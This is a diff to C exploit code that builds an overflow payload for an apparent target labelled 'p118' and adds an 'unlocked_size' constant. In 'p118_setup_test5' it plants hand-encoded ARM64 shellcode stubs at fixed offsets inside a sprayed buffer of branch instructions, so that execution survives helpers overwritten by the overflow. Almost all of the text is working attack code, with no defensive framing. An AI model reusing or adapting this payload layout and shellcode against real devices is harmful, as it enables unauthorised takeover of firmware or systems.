@@ -7,6 +7,7 @@
 
 static const int p118_offset = 0x2a7000; //0x3f7030; //0x400000;
 static const int p118_size   = 0x400f90; //0x3fc030; //0x408000;
+static const int p118_unlocked_size = 0xb40f90;
 
 static const int64_t p118_test3_hitadj = -0x97ffecddLL + 0x322D8LL - 4LL;
 static const int64_t p118_test3_baseadj = -(0x97ffecddLL + 0x322D8LL);
@@ -304,6 +305,31 @@ static void p118_setup_test5(unsigned char *buff, int size, int offset, int payl
     for (i = offset + shift; i < size; i += bs) {
         for (j = 0; j < bs; j += 4)
             OPCODE(buff + i + j, 0x00, 0x00, 0xc0, 0x14);       // b  #0x3000000 = [ 00 00 c0 14 ]]
+        /* Provide working low-page helper stubs so the handler does not rely
+         * on stale i-cache for helpers overwritten by the overflow. */
+        {
+            static const uint32_t strlen_stub[] = {
+                0xaa0003e1, 0x39400022, 0x34000062, 0x91000421,
+                0x17fffffd, 0xcb000020, 0xd65f03c0,
+            };
+            static const uint32_t copy_stub[] = {
+                0xb40000a3, 0x38401444, 0x38001404, 0xf1000463,
+                0x54ffffa1, 0xd65f03c0,
+            };
+            static const uint32_t zero_stub[] = {
+                0x52800000, 0xd65f03c0,   // mov w0,#0 ; ret
+            };
+            int k;
+            for (k = 0; k < (int)(sizeof(strlen_stub) / sizeof(strlen_stub[0])); k++)
+                *(uint32_t *)(buff + i + 0x258 + 4 * k) = strlen_stub[k];
+            for (k = 0; k < (int)(sizeof(copy_stub) / sizeof(copy_stub[0])); k++)
+                *(uint32_t *)(buff + i + 0x300 + 4 * k) = copy_stub[k];
+            *(uint32_t *)(buff + i + 0xf2c) = 0x17fffcf5; // b #0x300 (copy stub)
+            for (k = 0; k < (int)(sizeof(zero_stub) / sizeof(zero_stub[0])); k++) {
+                *(uint32_t *)(buff + i + 0x47c + 4 * k) = zero_stub[k];
+                *(uint32_t *)(buff + i + 0x4c0 + 4 * k) = zero_stub[k];
+            }
+        }
         /*for (j = 0; j < 0xbf8; j += 4) {
                 uint8_t b0 = (((0xbf8 - j) / 4) >> 0) & 0xff;
                 uint8_t b1 = (((0xbf8 - j) / 4) >> 8) & 0xff;
